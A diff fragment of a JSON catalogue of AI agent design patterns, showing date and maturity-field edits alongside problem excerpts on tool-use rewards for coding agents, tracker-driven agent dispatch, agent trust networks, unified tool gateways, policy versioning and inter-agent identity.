+    "excerpt": "\n## Problem\nCoding agents often underutilize specialized tools (for example, compilers, linters, test runners) when left to optimize only for final task success. They default to \"thinking\" tokens—generating internal chain-of-thought—instead of invoking external tools, which can slow down development and lead to suboptimal code outputs.\n\n- Reasoning models trained in the R1 style are, as the source talk puts it, single-turn reasoners that are not yet general-purpose agents. In the reading of the author of this pattern, they reason in thinking tokens by default and do not reliably reach for tools unless the reward structure makes tool use pay off.\n- Without intermediate incentives, the agent has no incentive to write code, compile, or run tests until the very end.\n- Sparse final rewards provide insufficient signal for learning optimal tool-use patterns across multi-step episodes."
   },
   {
     "title": "Tool Use Steering via Prompting",
@@ -7749,7 +7737,6 @@
     "slug": "tracker-as-desired-state-reconciliation",
     "id": "tracker-as-desired-state-reconciliation",
     "summary": "Derive agent dispatch by re-reading workflow states in the team's issue tracker every tick, keeping only a short-lived claim locally, so missed events, restarts, and human edits all self-heal.",
-    "maturity": "maturing",
     "complexity": "medium",
     "impact": "high",
     "signals": [
@@ -7777,7 +7764,7 @@
       "coding",
       "ops"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nAn orchestrator that dispatches long-running agents needs to answer two questions continuously: *what work exists*, and *is it still wanted*. Two common answers both fail in production.\n\n**Edge-triggered dispatch.** A webhook or event fires and an agent starts. If the delivery is lost — receiver redeploy, outage, rate limit, a paused queue — the work silently never happens. Nothing is wrong anywhere; there is simply no record that anything should have occurred. Replaying the event stream is not a fix, because a second `issue.assigned` delivery starts a second agent.\n\n**A private queue inside the orchestrator.** Now there are two systems of record. The board says `In Review`; the orchestrator's table says `running`. They drift, and the drift is invisible until someone asks why an agent is still burning tokens on a ticket that was closed yesterday. Worse, the human's natural control gesture — dragging a card — does nothing, so cancellation needs a second control surface that the team does not have open.\n\nBoth failures share a root cause: dispatch is derived from *events about* the work rather than from *the state of* the work. That also leaves crash recovery as bespoke resume logic, and leaves the audit trail in agent logs no one reads instead of on the ticket everyone reads."
@@ -7872,7 +7859,7 @@
       "New agents need trust at once with no vouches (cold start)",
       "Identities are cheap to create and Sybil attacks are a risk"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "unverified",
     "excerpt": "\n## Problem\nWhen autonomous agents interact without a central authority, trust decisions are binary: either you trust an agent completely or you do not trust it at all. There is no mechanism to derive partial, evidence-based trust from indirect relationships.\n\nTraditional approaches fail in different ways:\n- **Central registries** create single points of failure and require all agents to trust the same authority.\n- **Self-asserted identity** (claiming \"I am X\") provides no verification — any agent can claim any identity.\n- **Binary web-of-trust** (PGP model) only answers \"is this key valid?\" but not \"how much should I trust this agent's competence or intent?\"\n\nAgents need a way to build trust networks where trust propagates through verified relationships, decays with distance, and remains auditable end-to-end."
@@ -7933,7 +7920,6 @@
     "slug": "unified-tool-gateway",
     "id": "unified-tool-gateway",
     "summary": "Route all agent tool calls through a single gateway that handles discovery, authentication, billing, and execution across many heterogeneous providers.",
-    "maturity": "maturing",
     "complexity": "medium",
     "effort": "days",
     "impact": "high",
@@ -7969,7 +7955,7 @@
       "infrastructure",
       "ops"
     ],
-    "updated_at": "2026-12-12",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-10",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nAs agent capabilities grow, they need access to an expanding set of external tools — web search, image generation, competitor research, security scanning, video production, and more. Each tool typically requires its own API key, authentication flow, rate-limiting logic, and billing integration.\n\nThis creates several compounding problems:\n\n* **Credential sprawl**: Agents or their operators must manage dozens of API keys across different providers, each with different authentication schemes.\n* **Integration tax**: Every new tool requires custom integration code — error handling, retries, schema translation, and response normalization.\n* **Billing fragmentation**: Usage is scattered across many provider dashboards, making cost tracking and budget enforcement difficult.\n* **Discovery overhead**: Agents have no unified way to find what tools are available or what capabilities they can access."
@@ -8085,7 +8071,7 @@
       "Policy is fixed and never changes",
       "Team needs fast policy iteration without review gates"
     ],
-    "updated_at": "2026-11-25",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nWhen agents can modify policy/constitution text, safety regressions can be introduced gradually and go unnoticed. Without versioning, signatures, and policy review gates, teams cannot prove who changed what, why it changed, or whether critical safeguards were weakened."
@@ -8428,7 +8414,7 @@
       "Single agent with no inter-agent calls",
       "Team cannot operate key rotation and revocation"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nIn multi-agent systems, trust boundaries are often implicit: agents communicate by convention without verifiable identity, and delegation chains are hard to audit. This enables impersonation, privilege confusion, and unverifiable task delegation."
